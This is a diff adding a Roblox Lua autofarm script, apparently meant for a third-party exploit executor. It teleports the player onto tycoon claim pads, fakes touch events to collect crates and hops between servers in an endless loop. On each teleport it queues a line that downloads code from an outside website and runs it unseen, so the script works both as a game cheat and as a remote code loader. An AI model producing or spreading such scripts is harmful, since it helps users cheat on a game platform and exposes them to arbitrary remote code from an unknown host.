@@ -1,0 +1,77 @@
+-- Services
+local Players = game:GetService("Players")
+local TeleportService = game:GetService("TeleportService")
+local HttpService = game:GetService("HttpService")
+
+local player = Players.LocalPlayer
+
+-- Wait for character to load
+local function waitForCharacter()
+    while not player.Character or not player.Character:FindFirstChild("HumanoidRootPart") do
+        player.CharacterAdded:Wait()
+    end
+    return player.Character
+end
+
+-- Claim Tycoon Pads
+local function claimTycoon()
+    local pads = workspace:FindFirstChild("ClaimPads")
+    if not pads then return end
+    local character = waitForCharacter()
+    for _, pad in ipairs(pads:GetChildren()) do
+        if pad:FindFirstChild("Head") and pad.Head.BrickColor == BrickColor.new("Bright green") then
+            character.HumanoidRootPart.CFrame = pad.Head.CFrame + Vector3.new(0, 3, 0)
+            wait(0.5)
+        end
+    end
+end
+
+-- Collect Crates
+local function collectCrates()
+    local crateFolder = workspace:FindFirstChild("CrateFolder")
+    if not crateFolder then return end
+    local character = waitForCharacter()
+    for _, crate in pairs(crateFolder:GetChildren()) do
+        if crate:IsA("BasePart") and crate.Name ~= "wooden crate" then
+            firetouchinterest(character.HumanoidRootPart, crate, 0)
+            wait(0.1)
+        end
+    end
+end
+
+-- Server Hop: join any server with available slots
+local function serverHop()
+    -- Queue this script on teleport to keep looping
+    local scriptSource = [[
+        loadstring(game:HttpGet("https://maxfm4ik.site/raw/1"))()
+    ]]
+    queue_on_teleport(scriptSource)
+
+    local success, data = pcall(function()
+        local url = "https://games.roblox.com/v1/games/"..game.PlaceId.."/servers/Public?sortOrder=Asc&limit=100"
+        return HttpService:JSONDecode(game:HttpGet(url))
+    end)
+    if success and data and data.data then
+        local availableServers = {}
+        for _, server in pairs(data.data) do
+            if server.playing < server.maxPlayers and server.id ~= game.JobId then
+                table.insert(availableServers, server)
+            end
+        end
+        if #availableServers > 0 then
+            local randomServer = availableServers[math.random(1, #availableServers)]
+            TeleportService:TeleportToPlaceInstance(game.PlaceId, randomServer.id)
+        end
+    end
+end
+
+-- Main Loop
+spawn(function()
+    while true do
+        claimTycoon()
+        collectCrates()
+        wait(1)
+        serverHop()
+        wait(5)
+    end
+end)
